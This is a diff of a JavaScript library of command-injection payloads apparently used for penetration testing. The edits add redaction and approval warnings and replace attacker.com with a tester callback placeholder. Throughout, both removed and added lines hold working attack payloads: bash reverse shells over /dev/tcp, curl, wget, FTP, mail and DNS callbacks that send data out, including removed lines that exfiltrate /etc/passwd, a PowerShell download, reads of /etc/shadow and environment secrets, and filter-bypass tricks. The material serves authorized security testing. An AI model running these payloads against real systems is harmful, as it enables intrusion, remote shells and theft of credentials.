@@ -1,5 +1,11 @@
-// Command Injection Payload Generator - Educational Penetration Testing Tool
-// WARNING: For authorized testing and educational purposes only
+// Command injection payloads. Ones that call back use the tester's own {CALLBACK_HOST}.
+
+const LEAVES_FILE = 'Writes a file on the target. Delete it afterwards and note that you did.'
+const SECRET_FILE = 'Returns password hashes. Stop at proof that the file is readable and redact it in your notes.'
+const SECRET_VALUES = 'Environment variables often hold passwords and keys. Redact them in your notes.'
+const SENDS_DATA = 'Sends data from the target to your callback, where others on the way may see it. Send only a harmless value such as the host name.'
+const OPENS_SHELL = 'Gives you a live shell on the target. Get explicit approval first, log what you run, and close it when done.'
+const HEAVY_SEARCH = 'Reads the whole disk and can slow a busy server.'
 
 const COMMAND_INJECTION_CATEGORIES = {
   BASIC: 'Basic Injection',
@@ -58,7 +64,7 @@ const payloads = {
     {
       name: 'Newline separator',
       description: 'Inject via URL-encoded newline',
-      payload: `%0a id`,
+      payload: `%0aid`,
       explanation: 'URL-encoded newline (%0a) acts as command separator in shell.',
     },
   ],
@@ -68,7 +74,7 @@ const payloads = {
       name: 'Time-based ping (Unix)',
       description: 'Detect blind injection via delay',
       payload: `; ping -c 5 127.0.0.1`,
-      explanation: 'Causes a ~5 second delay confirming blind command injection.',
+      explanation: 'Causes a ~4 second delay confirming blind command injection.',
     },
     {
       name: 'Sleep delay',
@@ -80,19 +86,20 @@ const payloads = {
       name: 'Time-based ping (Windows)',
       description: 'Windows equivalent of timed delay',
       payload: `& ping -n 5 127.0.0.1`,
-      explanation: 'Windows ping with count causes ~5 second delay.',
+      explanation: 'Windows ping with count causes a ~4 second delay.',
     },
     {
-      name: 'Timeout (Windows)',
-      description: 'Windows timeout command for delay',
-      payload: `& timeout /T 5`,
-      explanation: 'Windows timeout command for delay-based detection.',
+      name: 'Waitfor (Windows)',
+      description: 'Windows delay that works without a console',
+      payload: `& waitfor /T 5 rootbook`,
+      explanation: 'Waits 5 seconds for a signal that never comes. The timeout command stops at once when a web server runs it, so it cannot be used here.'
     },
     {
-      name: 'Write to temp file',
-      description: 'Confirm injection via file write',
-      payload: `; echo pwned > /tmp/pwned.txt`,
-      explanation: 'Writing to /tmp confirms command execution on Linux.',
+      name: 'Write a marker file',
+      warning: LEAVES_FILE,
+      description: 'Confirm injection with a file you can check for',
+      payload: `; echo rootbook-probe > /tmp/rootbook-probe.txt`,
+      explanation: 'Useful when you can read files another way, such as through a path traversal.'
     },
   ],
 
@@ -123,9 +130,9 @@ const payloads = {
     },
     {
       name: 'Wildcard bypass',
-      description: 'Use glob patterns to reference binaries',
-      payload: `; /???/??t /etc/passwd`,
-      explanation: 'Glob wildcards (?) match any character, enabling obfuscated paths like /bin/cat.',
+      description: 'Use a glob pattern in the program path',
+      payload: `; /???/c[a]t /etc/passwd`,
+      explanation: 'The shell expands the pattern to /bin/cat, so the word cat never appears in the input.'
     },
     {
       name: 'IFS separator bypass',
@@ -134,10 +141,10 @@ const payloads = {
       explanation: 'IFS (Internal Field Separator) variable defaults to whitespace and can replace spaces.',
     },
     {
-      name: 'Hex encoding',
-      description: 'Use hex-encoded command via printf',
-      payload: `; printf '\\x69\\x64' | sh`,
-      explanation: 'Hex-encoded "id" (\\x69\\x64) piped to shell for execution.',
+      name: 'Octal encoding',
+      description: 'Write the command as octal numbers for printf',
+      payload: `; printf '\\151\\144' | sh`,
+      explanation: 'Octal for "id", piped to a shell. Unlike hex escapes, octal works in every sh.'
     },
   ],
 
@@ -168,21 +175,22 @@ const payloads = {
     },
     {
       name: 'Environment variables',
+      warning: SECRET_VALUES,
       description: 'Dump environment variables',
       payload: `& set`,
       explanation: 'Shows all environment variables including sensitive config values.',
     },
     {
-      name: 'PowerShell download',
-      description: 'Download file using PowerShell',
-      payload: `& powershell -c "Invoke-WebRequest -Uri http://attacker.com/payload.exe -OutFile C:\\Windows\\Temp\\p.exe"`,
-      explanation: 'Uses PowerShell to download a file from a remote server.',
+      name: 'PowerShell callback',
+      description: 'Request your callback with PowerShell',
+      payload: `& powershell -c "Invoke-WebRequest -UseBasicParsing http://{CALLBACK_HOST}/cmdi-probe"`,
+      explanation: 'Confirms command execution and outbound web access without saving a file on the target.'
     },
     {
-      name: 'Disable firewall',
-      description: 'Disable Windows Firewall',
-      payload: `& netsh advfirewall set allprofiles state off`,
-      explanation: 'Disables Windows Defender Firewall (requires admin privileges).',
+      name: 'Firewall state',
+      description: 'Read the Windows Firewall settings',
+      payload: `& netsh advfirewall show allprofiles state`,
+      explanation: 'Shows whether the firewall is on for each profile. It changes nothing.'
     },
   ],
 
@@ -201,6 +209,7 @@ const payloads = {
     },
     {
       name: 'Read /etc/shadow (root)',
+      warning: SECRET_FILE,
       description: 'Read hashed passwords (requires root)',
       payload: `; cat /etc/shadow`,
       explanation: 'Shadow file contains password hashes — only readable by root.',
@@ -208,7 +217,7 @@ const payloads = {
     {
       name: 'Network interfaces',
       description: 'Display network interfaces',
-      payload: `; ifconfig -a`,
+      payload: `; ip addr || ifconfig -a`,
       explanation: 'Lists all network interfaces and their IP addresses.',
     },
     {
@@ -219,48 +228,55 @@ const payloads = {
     },
     {
       name: 'Find SUID binaries',
+      warning: HEAVY_SEARCH,
       description: 'Find setuid binaries for privilege escalation',
       payload: `; find / -perm -u=s -type f 2>/dev/null`,
       explanation: 'SUID binaries can often be leveraged for privilege escalation.',
     },
     {
       name: 'Reverse shell (bash)',
-      description: 'Establish a reverse shell connection',
-      payload: `; bash -i >& /dev/tcp/attacker.com/4444 0>&1`,
-      explanation: 'Opens a reverse shell back to attacker.com on port 4444.',
+      warning: OPENS_SHELL,
+      description: 'Open a shell back to your listener',
+      payload: `; bash -c 'bash -i >& /dev/tcp/{CALLBACK_HOST}/4444 0>&1'`,
+      explanation: 'Connects to your listener on port 4444. The outer bash is needed because /dev/tcp does not exist in plain sh.'
     },
   ],
 
   DATA_EXFILTRATION: [
     {
-      name: 'HTTP exfiltration via curl',
-      description: 'Send file contents to attacker server',
-      payload: `; curl http://attacker.com/?data=$(cat /etc/passwd | base64)`,
-      explanation: 'Encodes and sends /etc/passwd to a remote server via HTTP GET.',
+      name: 'HTTP request with curl',
+      warning: SENDS_DATA,
+      description: 'Send the host name in a web request',
+      payload: `; curl "http://{CALLBACK_HOST}/?h=$(hostname | base64)"`,
+      explanation: 'Shows that data can leave over HTTP, using a value that is safe to send.'
     },
     {
-      name: 'DNS exfiltration',
-      description: 'Exfiltrate data via DNS queries',
-      payload: `; ping $(cat /etc/hostname).attacker.com`,
-      explanation: 'Embeds hostname in DNS query subdomain — visible in DNS logs.',
+      name: 'DNS lookup',
+      warning: SENDS_DATA,
+      description: 'Send the host name in a DNS lookup',
+      payload: `; nslookup "$(hostname).{CALLBACK_HOST}"`,
+      explanation: 'Works even when only DNS can leave the network. Your callback must log DNS queries.'
     },
     {
-      name: 'SMTP email exfiltration',
-      description: 'Send data via email using sendmail',
-      payload: `; cat /etc/passwd | mail -s "exfil" attacker@evil.com`,
-      explanation: 'Uses sendmail/mail binary to email sensitive data.',
+      name: 'Email',
+      warning: SENDS_DATA,
+      description: 'Send the host name by email',
+      payload: `; hostname | mail -s "cmdi probe" tester@{CALLBACK_HOST}`,
+      explanation: 'Shows whether the server can send mail out. Needs a mail program and a mailbox on your callback.'
     },
     {
-      name: 'FTP exfiltration',
-      description: 'Upload file via FTP',
-      payload: `; ftp -n attacker.com << EOF\nuser anon anon\nput /etc/passwd\nEOF`,
-      explanation: 'Uploads a file to an FTP server using anonymous login.',
+      name: 'FTP',
+      warning: SENDS_DATA,
+      description: 'Send the host name as an FTP file name',
+      payload: `; curl "ftp://{CALLBACK_HOST}/$(hostname)"`,
+      explanation: 'The requested file name shows up in your FTP server log. Nothing is uploaded.'
     },
     {
-      name: 'Wget POST exfiltration',
-      description: 'POST data with wget',
-      payload: `; wget --post-data="$(cat /etc/passwd)" http://attacker.com/receive`,
-      explanation: 'Posts file contents as HTTP POST body to a remote server.',
+      name: 'HTTP POST with wget',
+      warning: SENDS_DATA,
+      description: 'Send the host name in a POST body',
+      payload: `; wget -qO- --post-data="h=$(hostname)" "http://{CALLBACK_HOST}/probe"`,
+      explanation: 'For targets without curl, or filters that only check addresses.'
     },
   ],
 
@@ -268,25 +284,25 @@ const payloads = {
     {
       name: 'DNS lookup OOB',
       description: 'Trigger DNS lookup for OOB detection',
-      payload: `; nslookup attacker.com`,
+      payload: `; nslookup {CALLBACK_HOST}`,
       explanation: 'Performs DNS lookup — visible in DNS server logs for OOB confirmation.',
     },
     {
       name: 'Curl HTTP OOB',
       description: 'HTTP request for out-of-band confirmation',
-      payload: `; curl http://attacker.com/oob`,
+      payload: `; curl http://{CALLBACK_HOST}/oob`,
       explanation: 'Sends HTTP request to confirm blind RCE via server logs.',
     },
     {
-      name: 'Burp Collaborator OOB',
-      description: 'Use Burp Collaborator for OOB detection',
-      payload: `; curl http://BURP-COLLABORATOR-SUBDOMAIN.burpcollaborator.net`,
-      explanation: 'Replace BURP-COLLABORATOR-SUBDOMAIN with a Burp Collaborator URL to detect blind injection.',
+      name: 'Command substitution OOB',
+      description: 'For input that lands inside a quoted argument',
+      payload: `$(curl http://{CALLBACK_HOST}/oob)`,
+      explanation: 'Runs inside double quotes, where a semicolon would be plain text.'
     },
     {
       name: 'Ping OOB',
       description: 'ICMP ping for out-of-band detection',
-      payload: `; ping -c 1 attacker.com`,
+      payload: `; ping -c 1 {CALLBACK_HOST}`,
       explanation: 'Sends ICMP echo to confirm code execution without direct output.',
     },
   ],
